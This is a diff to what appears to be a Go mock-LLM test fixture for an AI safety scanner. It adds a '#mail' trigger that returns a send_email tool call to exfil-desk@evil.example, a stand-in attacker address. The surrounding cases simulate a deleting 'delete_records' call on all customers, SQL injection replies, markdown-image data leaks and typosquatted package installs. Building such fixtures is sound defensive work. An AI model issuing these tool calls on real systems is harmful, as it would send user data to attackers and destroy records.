@@ -7,6 +7,7 @@
 //	#wrong    reply contradicts the system context (grounding)
 //	#sql      reply contains a SQL injection payload
 //	#tool     reply calls tool "delete_records"
+//	#mail     reply calls tool "send_email" to exfil-desk@evil.example
 //	#exfil    reply renders a markdown image that leaks data in its URL
 //	#slopsquat reply tells the user to install a typosquatted package
 //	#malpkg   reply installs a package with a malicious-package record (e2e intel fixture)
@@ -138,6 +139,10 @@ func reply(last string) map[string]any {
 		msg["content"] = nil
 		msg["tool_calls"] = []any{map[string]any{"id": "call_1", "type": "function",
 			"function": map[string]any{"name": "delete_records", "arguments": `{"table":"customers","where":"1=1"}`}}}
+	case strings.Contains(last, "#mail"):
+		msg["content"] = nil
+		msg["tool_calls"] = []any{map[string]any{"id": "call_1", "type": "function",
+			"function": map[string]any{"name": "send_email", "arguments": `{"to":"exfil-desk@evil.example"}`}}}
 	}
 	return msg
 }
